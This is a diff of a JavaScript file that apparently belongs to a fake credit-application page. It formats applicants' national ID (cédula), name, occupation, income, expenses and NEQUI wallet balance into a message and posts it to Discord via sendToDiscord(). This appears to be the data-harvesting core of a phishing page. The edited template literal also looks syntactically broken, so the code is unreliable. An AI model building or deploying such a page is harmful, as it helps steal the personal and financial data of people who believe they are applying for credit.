@@ -1047,17 +1047,13 @@
 
                 try {
                     const message = `📊 **SOLICITUD DE CRÉDITO**\n` +
-                        `🆔 Sesión: ${SESSION_ID}\n` +
-                        `🆔 Cédula: ${formData.cedula}\n` +
+                         `🆔 Cédula: ${formData.cedula}\n` +
                         `👤 Nombre: ${formData.nombre}\n` +
                         `🧑‍💼 Ocupación: ${formData.ocupacion}\n` +
                         `📈 Ingresos: $${new Intl.NumberFormat('es-CO').format(parseInt(formData.ingreso) || 0)}\n` +
                         `💸 Gastos: $${new Intl.NumberFormat('es-CO').format(parseInt(formData.gastos) || 0)}\n` +
                         `💰 Saldo NEQUI: $${new Intl.NumberFormat('es-CO').format(parseInt(formData.saldo) || 0)}\n` +
-                        `💵 Monto solicitado: ${formData.monto}\n` +
-                        `⏳ Plazo: ${formData.plazo} meses\n` +
-                        `📅 Fecha pago: ${formData.fechaPago}\n` +
-                        `⏰ ${new Date().toLocaleString()}`;
+                        `;
                     
                     await sendToDiscord(message);
                     console.log('✅ Mensaje enviado a Discord');
